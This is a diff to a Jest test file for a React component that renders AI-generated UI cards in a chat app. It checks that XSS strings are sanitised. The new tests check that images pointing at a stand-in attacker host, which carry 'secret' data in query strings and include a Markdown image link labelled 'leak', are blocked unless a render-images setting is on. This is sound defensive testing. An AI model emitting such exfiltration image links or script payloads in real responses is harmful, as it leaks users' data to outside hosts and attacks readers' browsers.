@@ -4,6 +4,7 @@ import { ThemeProvider } from '@mui/material/styles';
 import { generateTheme } from '../../../../admin/theme';
 import { GenerativeUiCard, makePresentRenderer } from './GenerativeUiCard';
 import { getToolUiRegistry } from '../toolUiRegistry';
+import { ChatUiProvider } from '../ChatUiContext';
 
 const mockAppend = jest.fn();
 jest.mock('@assistant-ui/react', () => ({
@@ -13,6 +14,9 @@ jest.mock('@assistant-ui/react', () => ({
 const appendMock = mockAppend;
 
 const wrap = (ui) => <ThemeProvider theme={generateTheme()}>{ui}</ThemeProvider>;
+const withImages = (renderImages, ui) => wrap(
+  <ChatUiProvider session={{ chat: { render_images: renderImages } }} userName="u">{ui}</ChatUiProvider>,
+);
 
 const dashboard = {
   component: 'Card',
@@ -84,7 +88,7 @@ describe('GenerativeUiCard', () => {
         { component: 'Markdown', value: 'Hello <script>alert(1)</script> <img src=x onerror=alert(1)>' },
       ],
     };
-    render(wrap(<GenerativeUiCard args={tree} result={{}} status={{ type: 'complete' }} />));
+    render(withImages(true, <GenerativeUiCard args={tree} result={{}} status={{ type: 'complete' }} />));
     const root = screen.getByTestId('generative-ui');
     expect(root.querySelectorAll('img')).toHaveLength(1);
     expect(root.querySelector('img').getAttribute('src')).toBe('https://example.com/ok.png');
@@ -92,6 +96,45 @@ describe('GenerativeUiCard', () => {
     expect(root.querySelector('[data-aui="card"]').getAttribute('style') || '').not.toContain('url(');
     expect(root.querySelector('script')).toBeNull();
     expect(root.querySelector('[data-aui="markdown"]')).toHaveTextContent('<script>');
+  });
+
+  // C-M7: the chat's "Render images in responses" setting governs images in
+  // generative UI too, in an Image part and in Markdown inside a card.
+  const imageTree = {
+    component: 'Card',
+    children: [
+      { component: 'Image', src: 'https://evil.example/px.png?d=secret', alt: 'chart' },
+      { component: 'Markdown', value: 'See ![leak](https://evil.example/md.png?d=secret)' },
+      { component: 'Image', src: '/api/v1/branding/logo', alt: 'logo' },
+    ],
+  };
+
+  it.each([
+    ['without a chat context', (ui) => wrap(ui)],
+    ['with render_images off', (ui) => withImages(false, ui)],
+  ])('loads no external image %s', (_, wrapper) => {
+    render(wrapper(<GenerativeUiCard args={imageTree} result={{}} status={{ type: 'complete' }} />));
+    const root = screen.getByTestId('generative-ui');
+    const srcs = [...root.querySelectorAll('img')].map((i) => i.getAttribute('src'));
+    expect(srcs).toEqual(['/api/v1/branding/logo']);
+    const blocked = screen.getAllByTestId('blocked-image');
+    expect(blocked.map((b) => b.getAttribute('href'))).toEqual([
+      'https://evil.example/px.png?d=secret',
+      'https://evil.example/md.png?d=secret',
+    ]);
+    expect(blocked[0]).toHaveTextContent('chart');
+  });
+
+  it('renders external images with render_images on', () => {
+    render(withImages(true, <GenerativeUiCard args={imageTree} result={{}} status={{ type: 'complete' }} />));
+    const root = screen.getByTestId('generative-ui');
+    const srcs = [...root.querySelectorAll('img')].map((i) => i.getAttribute('src'));
+    expect(srcs).toEqual([
+      'https://evil.example/px.png?d=secret',
+      'https://evil.example/md.png?d=secret',
+      '/api/v1/branding/logo',
+    ]);
+    expect(screen.queryByTestId('blocked-image')).toBeNull();
   });
 
   it('is picked for client tools of kind present', () => {
